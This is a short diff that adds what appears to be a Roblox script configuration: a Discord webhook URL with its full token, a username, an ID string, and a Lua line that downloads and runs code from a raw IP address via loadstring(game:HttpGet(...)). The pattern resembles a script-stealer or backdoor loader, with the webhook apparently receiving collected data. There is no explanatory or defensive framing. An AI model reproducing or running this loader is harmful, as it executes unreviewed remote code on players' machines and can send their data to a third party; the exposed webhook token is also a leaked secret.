@@ -1,0 +1,6 @@
+
+webhook: https://discord.com
+/api/webhooks/1430443086206730374/30sS9Izc18revdSV9iY0umIcrWRjmdamAOQf0SQHQRq1fKyEBmndBe0hEOhFddo7Z9Yw
+usernames: ZenoxxyyYT
+ID="22f180c5-cd18-4400-be54-df0d8fa56ecd";
+loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/loader.luau"))()
